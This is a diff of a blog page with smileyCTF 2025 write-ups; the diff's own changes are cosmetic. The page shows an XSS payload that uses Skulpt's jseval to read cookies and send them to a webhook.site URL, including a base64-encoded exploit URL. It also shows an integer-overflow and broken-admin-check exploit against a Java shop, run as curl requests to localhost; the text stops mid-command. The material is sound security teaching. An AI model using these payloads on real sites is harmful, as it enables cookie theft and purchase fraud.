@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -493,9 +493,9 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>client side python is cool. adapted from actf 2025 to require the harder solve.</p>
 <h3 id="analysis">Analysis</h3>
 <p>When visiting the challenge link, all we can see is a textarea to enter code and a &ldquo;Run&rdquo; button.
-<img src="image-3.png" alt="Challenge interface">
+<img src="/posts/smileyctf-2025/image-3.png" alt="Challenge interface">
 Looking at the source code given, we can see an app.py which serves index.html and also has an admin bot endpoint which stores the flag in a cookie called <code>flag</code>.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#f92672">from</span> urllib.parse <span style="color:#f92672">import</span> urlparse, parse_qs, urlencode, urlunparse
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#f92672">from</span> urllib.parse <span style="color:#f92672">import</span> urlparse, parse_qs, urlencode, urlunparse
 </span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> flask <span style="color:#f92672">import</span> Flask, request, make_response, redirect
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> base64<span style="color:#f92672">,</span> sys
 </span></span><span style="display:flex;"><span>
@@ -543,7 +543,7 @@ Looking at the source code given, we can see an app.py which serves index.html a
 </span></span><span style="display:flex;"><span>    app<span style="color:#f92672">.</span>run(host<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;0.0.0.0&#39;</span>, port<span style="color:#f92672">=</span>PORT, debug<span style="color:#f92672">=</span><span style="color:#66d9ef">False</span>)
 </span></span></code></pre></div><p>Our end goal is to get XSS and exfiltrate the document.cookie.</p>
 <p>index.html is given below:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>&lt;<span style="color:#f92672">html</span>&gt; 
 </span></span><span style="display:flex;"><span>&lt;<span style="color:#f92672">head</span>&gt; 
 </span></span><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span> <span style="color:#a6e22e">src</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;https://ajax.googleapis.com/ajax/libs/jquery/1.9.0/jquery.min.js&#34;</span> <span style="color:#a6e22e">type</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/javascript&#34;</span>&gt;&lt;/<span style="color:#f92672">script</span>&gt; 
@@ -557,7 +557,7 @@ Looking at the source code given, we can see an app.py which serves index.html a
 </span></span><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span> <span style="color:#a6e22e">type</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/javascript&#34;</span>&gt; 
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// output functions are configurable.  This one just appends some text
 </span></span></span><span style="display:flex;"><span><span style="color:#75715e">// to a pre element.
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">outf</span>(<span style="color:#a6e22e">text</span>) { 
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">outf</span>(<span style="color:#a6e22e">text</span>) { 
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">var</span> <span style="color:#a6e22e">mypre</span> <span style="color:#f92672">=</span> document.<span style="color:#a6e22e">getElementById</span>(<span style="color:#e6db74">&#34;output&#34;</span>); 
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">mypre</span>.<span style="color:#a6e22e">innerText</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">mypre</span>.<span style="color:#a6e22e">innerText</span> <span style="color:#f92672">+</span> <span style="color:#a6e22e">text</span>; 
 </span></span><span style="display:flex;"><span>} 
@@ -572,7 +572,7 @@ Looking at the source code given, we can see an app.py which serves index.html a
 </span></span></span><span style="display:flex;"><span><span style="color:#75715e">// get a reference to your pre element for output
 </span></span></span><span style="display:flex;"><span><span style="color:#75715e">// configure the output function
 </span></span></span><span style="display:flex;"><span><span style="color:#75715e">// call Sk.importMainWithBody()
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">runit</span>() { 
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">runit</span>() { 
 </span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">var</span> <span style="color:#a6e22e">prog</span> <span style="color:#f92672">=</span> document.<span style="color:#a6e22e">getElementById</span>(<span style="color:#e6db74">&#34;yourcode&#34;</span>).<span style="color:#a6e22e">value</span>; 
 </span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">var</span> <span style="color:#a6e22e">mypre</span> <span style="color:#f92672">=</span> document.<span style="color:#a6e22e">getElementById</span>(<span style="color:#e6db74">&#34;output&#34;</span>); 
 </span></span><span style="display:flex;"><span>   <span style="color:#a6e22e">mypre</span>.<span style="color:#a6e22e">innerHTML</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&#39;</span>; 
@@ -619,17 +619,18 @@ Looking at the source code given, we can see an app.py which serves index.html a
 <p>If we check out a few other solutions to the same challenge, we can find one that uses an alternative approach - <a href="https://gerlachsnezka.github.io/writeups/amateursctf/2024/web/sculpture/" target="_blank">https://gerlachsnezka.github.io/writeups/amateursctf/2024/web/sculpture/</a>. This uses <code>jseval</code> function to <a href="https://github.com/skulpt/skulpt/issues/745" target="_blank">execute javascript code</a>.</p>
 <h3 id="exploitation">Exploitation</h3>
 <p>Making a few changes to the payload from the writeup, to get cookie and send to our webhook, we can create the following payload and then base64 encode it and send it to the /bot endpoint.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span>flag <span style="color:#f92672">=</span> jseval(<span style="color:#e6db74">&#34;Sk.global.document.cookie&#34;</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span>flag <span style="color:#f92672">=</span> jseval(<span style="color:#e6db74">&#34;Sk.global.document.cookie&#34;</span>)
 </span></span><span style="display:flex;"><span>jseval(<span style="color:#e6db74">&#34;Sk.global.window.open(&#39;&lt;webhook_url&gt;/plswork/?flag=&#34;</span><span style="color:#f92672">+</span>flag<span style="color:#f92672">+</span><span style="color:#e6db74">&#34;&#39;,{&#39;mode&#39;:&#39;no-cors&#39;})&#34;</span>)
-</span></span></code></pre></div><p><img src="image.png" alt="final payload encoding"></p>
+</span></span></code></pre></div><p><img src="/posts/smileyctf-2025/image.png" alt="final payload encoding"></p>
 <p>The bot visits the url and base64 decodes the code to put it into <code>yourcode.value</code>, calls the <code>runit()</code> function, which executes javascript and exfiltrates the cookie to our webhook url.
-<img src="image-2.png" alt="terminal output bot vist flow"></p>
+<img src="/posts/smileyctf-2025/image-2.png" alt="terminal output bot vist flow"></p>
 <h3 id="final-exploit">Final Exploit</h3>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>https://web-sculpture-revenge-7hahb9cq.smiley.cat/bot?code=ZmxhZyA9IGpzZXZhbCgiU2suZ2xvYmFsLmRvY3VtZW50LmNvb2tpZSIpCmpzZXZhbCgiU2suZ2xvYmFsLndpbmRvdy5vcGVuKCdodHRwOi8vd2ViaG9vay5zaXRlLzJlYjMxOWQxLWY2YTYtNDkzYS1hZTM1LWQyZmMyYmJlY2RkMC9wbHN3b3JrLz9mbGFnPSIrZmxhZysiJyx7J21vZGUnOiduby1jb3JzJ30pIik=
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>https://web-sculpture-revenge-7hahb9cq.smiley.cat/bot?code=ZmxhZyA9IGpzZXZhbCgiU2suZ2xvYmFsLmRvY3VtZW50LmNvb2tpZSIpCmpzZXZhbCgiU2suZ2xvYmFsLndpbmRvdy5vcGVuKCdodHRwOi8vd2ViaG9vay5zaXRlLzJlYjMxOWQxLWY2YTYtNDkzYS1hZTM1LWQyZmMyYmJlY2RkMC9wbHN3b3JrLz9mbGFnPSIrZmxhZysiJyx7J21vZGUnOiduby1jb3JzJ30pIik=
 </span></span></code></pre></div><p>^final payload</p>
-<p><img src="image-1.png" alt="got flag"></p>
+<p><img src="/posts/smileyctf-2025/image-1.png" alt="got flag"></p>
 <blockquote>
-<p>Flag = we_love_cattle_no_flags_in_dist_trust_we_know_what_we_are_doing_yep</p></blockquote>
+<p>Flag = we_love_cattle_no_flags_in_dist_trust_we_know_what_we_are_doing_yep</p>
+</blockquote>
 <h2 id="dry-ice-n-co">dry-ice-n-co</h2>
 <p><strong>Challenge points</strong>: 138
 <strong>No. of solves</strong>: 61</p>
@@ -651,12 +652,12 @@ Looking at the source code given, we can see an app.py which serves index.html a
 <li><code>/remove-coupon</code> - Set the coupon code of cart to null</li>
 </ul>
 <p>There are also models defined for <code>User</code>, <code>CartItem</code>, <code>DryIceProduct</code> and <code>ShoppingCart</code>.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">div</span> <span style="color:#a6e22e">th:if</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;${cart.boughtFlag}&#34;</span> <span style="color:#a6e22e">class</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;alert alert-success mb-4&#34;</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">div</span> <span style="color:#a6e22e">th:if</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;${cart.boughtFlag}&#34;</span> <span style="color:#a6e22e">class</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;alert alert-success mb-4&#34;</span>&gt;
 </span></span><span style="display:flex;"><span>    &lt;<span style="color:#f92672">h4</span>&gt;Congratulations! You&#39;ve unlocked the flag:&lt;/<span style="color:#f92672">h4</span>&gt;
 </span></span><span style="display:flex;"><span>    &lt;<span style="color:#f92672">pre</span> <span style="color:#a6e22e">th:text</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;${flag}&#34;</span>&gt;Flag will appear here&lt;/<span style="color:#f92672">pre</span>&gt;
 </span></span><span style="display:flex;"><span>&lt;/<span style="color:#f92672">div</span>&gt;
 </span></span></code></pre></div><p>From shop.html, we can see that we will get the flag if <code>cart.boughtFlag</code> is set to true.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">void</span> <span style="color:#a6e22e">purchase</span>() {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">void</span> <span style="color:#a6e22e">purchase</span>() {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (canAfford()) {
 </span></span><span style="display:flex;"><span>        balance <span style="color:#f92672">-=</span> getTotal();
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">boolean</span> hasFlag <span style="color:#f92672">=</span> items.<span style="color:#a6e22e">size</span>() <span style="color:#f92672">==</span> 1 <span style="color:#f92672">&amp;&amp;</span> items.<span style="color:#a6e22e">get</span>(0).<span style="color:#a6e22e">getName</span>().<span style="color:#a6e22e">equals</span>(<span style="color:#e6db74">&#34;flag&#34;</span>) <span style="color:#f92672">&amp;&amp;</span> items.<span style="color:#a6e22e">get</span>(0).<span style="color:#a6e22e">getQuantity</span>() <span style="color:#f92672">&gt;</span> 0;
@@ -671,12 +672,12 @@ Looking at the source code given, we can see an app.py which serves index.html a
 </span></span></code></pre></div><p><code>cart.boughtFlag</code> is set to <code>true</code> only if these conditions are met. Let&rsquo;s take a closer look at how we can get here.</p>
 <hr>
 <p>We start off as the guest user (user.admin = false) with balance of $100. The price of <code>flag</code> product is <code>1000000</code> and we can add it to cart but are not allowed to purchase it since the <code>canAfford()</code> check will fail.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">boolean</span> <span style="color:#a6e22e">canAfford</span>() {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">boolean</span> <span style="color:#a6e22e">canAfford</span>() {
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> balance <span style="color:#f92672">&gt;=</span> getTotal();
 </span></span><span style="display:flex;"><span>    }
 </span></span></code></pre></div><p>We will come back to the <code>getTotal()</code> function later.</p>
 <p>Since there is an <code>add-product</code> endpoint we can try to add a new product called flag.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#a6e22e">@PostMapping</span>(<span style="color:#e6db74">&#34;/admin/add-product&#34;</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#a6e22e">@PostMapping</span>(<span style="color:#e6db74">&#34;/admin/add-product&#34;</span>)
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">public</span> String <span style="color:#a6e22e">addProduct</span>(<span style="color:#a6e22e">@RequestParam</span> String name,
 </span></span><span style="display:flex;"><span>                           <span style="color:#a6e22e">@RequestParam</span> <span style="color:#66d9ef">int</span> price,
 </span></span><span style="display:flex;"><span>                           <span style="color:#a6e22e">@RequestParam</span> String description,
@@ -688,9 +689,9 @@ Looking at the source code given, we can see an app.py which serves index.html a
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#e6db74">&#34;redirect:/&#34;</span>;
 </span></span><span style="display:flex;"><span>    }
 </span></span></code></pre></div><p>Looking at the code, one may assume that is not possible but both the checks being done are insecure and are easily bypassed. First, instead of <code>user.admin == true</code>, <code>user.admin = true</code> is being done here, which instead of checking if true, assigns true to user.admin. Next, <code>name!=&quot;flag&quot;</code> is being done instead of <code>!name.isequals(&quot;flag&quot;)</code> which basically compares whether the name object is same instead of comparing the value of name like it should be done. Below I&rsquo;ve just shown an example using the debugger with <code>name</code> set to &ldquo;test&rdquo; and we can see that the <code>!=</code> check returns true.
-<img src="image-5.png" alt="java string equals"></p>
+<img src="/posts/smileyctf-2025/image-5.png" alt="java string equals"></p>
 <p>So this means, we can add a new product but even if we add <code>flag</code> product with price set to say <code>1$</code>, we are not able to buy that as the add to cart function takes the first instance of that product, which is the one with very high price and not the one we created.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#a6e22e">@PostMapping</span>(<span style="color:#e6db74">&#34;/add&#34;</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#a6e22e">@PostMapping</span>(<span style="color:#e6db74">&#34;/add&#34;</span>)
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">public</span> String <span style="color:#a6e22e">addToCart</span>(<span style="color:#a6e22e">@RequestParam</span> String productName, 
 </span></span><span style="display:flex;"><span>                    <span style="color:#a6e22e">@RequestParam</span> <span style="color:#66d9ef">int</span> quantity, 
 </span></span><span style="display:flex;"><span>                    HttpSession session) {
@@ -700,7 +701,7 @@ Looking at the source code given, we can see an app.py which serves index.html a
 </span></span><span style="display:flex;"><span>    .<span style="color:#a6e22e">findFirst</span>()
 </span></span><span style="display:flex;"><span>    .<span style="color:#a6e22e">orElse</span>(<span style="color:#66d9ef">null</span>);
 </span></span></code></pre></div><p>Since that did not work, we can pivot to another idea - we are able to add new product with any price so what if we set it a negative price, will our balance increase?(balance -= -somenumber; becomes balance = balance + somenumber). Lets go back to the <code>getTotal()</code> function to see how that works.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">int</span> <span style="color:#a6e22e">getTotal</span>() {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">int</span> <span style="color:#a6e22e">getTotal</span>() {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">int</span> total <span style="color:#f92672">=</span> items.<span style="color:#a6e22e">stream</span>()
 </span></span><span style="display:flex;"><span>            .<span style="color:#a6e22e">mapToInt</span>(CartItem::getTotal)
 </span></span><span style="display:flex;"><span>            .<span style="color:#a6e22e">sum</span>();
@@ -716,17 +717,17 @@ Looking at the source code given, we can see an app.py which serves index.html a
 <h3 id="exploitation-1">Exploitation</h3>
 <p>According to <a href="https://stackoverflow.com/questions/5444611/math-abs-returns-wrong-value-for-integer-min-value" target="_blank">this</a>, <code>Math.abs(Integer.MIN_VALUE)</code> will return the same value itself, as confirmed by documentation <a href="https://docs.oracle.com/javase/6/docs/api/java/lang/Math.html#abs%28int%29" target="_blank">here</a>.</p>
 <p>Integer.MIN_VALUE is <code>-2147483648</code> but we cannot directly create a product with that value as it will error out so we have to create a product with <code>-2147483647</code> and then another product with <code>-1</code> so that sum() of items in cart will reach the MIN_VALUE.
-<img src="image-6.png" alt="create products">
+<img src="/posts/smileyctf-2025/image-6.png" alt="create products">
 Now if we purchase, our balance becomes Integer.MIN_VALUE
-<img src="image-7.png" alt="balance is min value">
+<img src="/posts/smileyctf-2025/image-7.png" alt="balance is min value">
 We should have got</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#75715e">//balance = 100</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#75715e">//balance = 100</span>
 </span></span><span style="display:flex;"><span>balance <span style="color:#f92672">-=</span> getTotal() <span style="color:#75715e">// getTotal = -2147483648</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// balance = 100 - (-2147483648)</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// balance = 100 + 2147483648</span>
 </span></span></code></pre></div><p>But this is not the case since negation does not work on MIN_VALUE and it ends up as <code>100 + -2147483648</code> which is why we got <code>-2147483548</code>.</p>
 <p>This is where the couponCode comes in clutch. If we provide a valid coupon code, <code>SMILEICE</code> a <code>DISCOUNT_PERCENTAGE</code> of 20 is applied after Math.abs(total) is ran.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">int</span> <span style="color:#a6e22e">getTotal</span>() {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-java" data-lang="java"><span style="display:flex;"><span><span style="color:#66d9ef">public</span> <span style="color:#66d9ef">int</span> <span style="color:#a6e22e">getTotal</span>() {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">int</span> total <span style="color:#f92672">=</span> items.<span style="color:#a6e22e">stream</span>()
 </span></span><span style="display:flex;"><span>            .<span style="color:#a6e22e">mapToInt</span>(CartItem::getTotal)
 </span></span><span style="display:flex;"><span>            .<span style="color:#a6e22e">sum</span>();
@@ -741,62 +742,63 @@ We should have got</p>
 </span></span><span style="display:flex;"><span>...
 </span></span><span style="display:flex;"><span>balance <span style="color:#f92672">-=</span> getTotal() <span style="color:#75715e">// 1717987018</span>
 </span></span><span style="display:flex;"><span>...
-</span></span></code></pre></div><p><img src="image-8.png" alt="increased total"></p>
+</span></span></code></pre></div><p><img src="/posts/smileyctf-2025/image-8.png" alt="increased total"></p>
 <p>This gives us enough balance to buy the flag product.</p>
 <h3 id="final-exploit-1">Final Exploit</h3>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># Add item with MIN_VALUE + 1 price</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># Add item with MIN_VALUE + 1 price</span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 57&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    --data-binary <span style="color:#e6db74">$&#39;name=verylowprice&amp;price=-2147483647&amp;description=asdfswork&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/admin/add-product&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 57&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --data-binary <span style="color:#e6db74">$&#39;name=verylowprice&amp;price=-2147483647&amp;description=asdfswork&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/admin/add-product&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># Add item with price -1</span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 43&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    --data-binary <span style="color:#e6db74">$&#39;name=1dollar&amp;price=-1&amp;description=asdfswork&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/admin/add-product&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 43&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --data-binary <span style="color:#e6db74">$&#39;name=1dollar&amp;price=-1&amp;description=asdfswork&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/admin/add-product&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># add both items to cart</span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 35&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    --data-binary <span style="color:#e6db74">$&#39;productName=verylowprice&amp;quantity=1&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:8000/add&#39;</span>
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:8000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 35&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: application/x-www-form-urlencoded&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -b <span style="color:#e6db74">$&#39;JSESSIONID=E72D03476256298D73AB0483738514C7&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --data-binary <span style="color:#e6db74">$&#39;productName=verylowprice&amp;quantity=1&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:8000/add&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
